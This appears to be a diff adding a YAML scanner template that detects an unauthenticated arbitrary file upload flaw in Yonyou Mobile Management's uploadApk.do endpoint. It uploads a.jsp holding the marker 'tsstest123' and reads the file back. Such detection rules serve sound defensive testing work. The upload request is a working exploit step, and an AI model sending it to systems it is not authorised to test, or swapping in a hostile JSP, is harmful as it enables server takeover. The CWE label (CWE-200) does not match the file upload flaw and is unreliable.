@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3168
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /maportal/appmanager/uploadApk.do
+    Headers: 'Content-Type: multipart/form-data; boundary=00content0boundary00'
+    PostData: "--00content0boundary00\r\nContent-Disposition: form-data; name=\"downloadpath\"; filename=\"a.jsp\"\r\n\r\ntsstest123\r\n--00content0boundary00--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /maupload/apk/a.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友移动管理系统uploadApk.do任意文件上传漏洞
+    Description: |-
+      用友移动系统管理是用友公司推出的一款移动办公解决方案，旨在帮助企业实现移动办公、提高管理效率和员工工作灵活性。它提供了一系列功能和工具，方便用户在移动设备上管理和处理企业的系统和业务。用友移动管理系统 uploadApk.do 接口存在任意文件上传漏洞，未经授权攻击者通过漏洞上传任意文件，最终可以获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文给出完整数据包与结果路径 http://xx.xx.xx.xx/maupload/apk/a.jsp（未授权上传，文件名即上传名）；第二步读回该固定路径，响应含上传内容标记串。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="用友-移动系统管理" - 登录页面
+  en:
+    Name: Yonyou Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/vd8gllm2xoxzhvm3
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
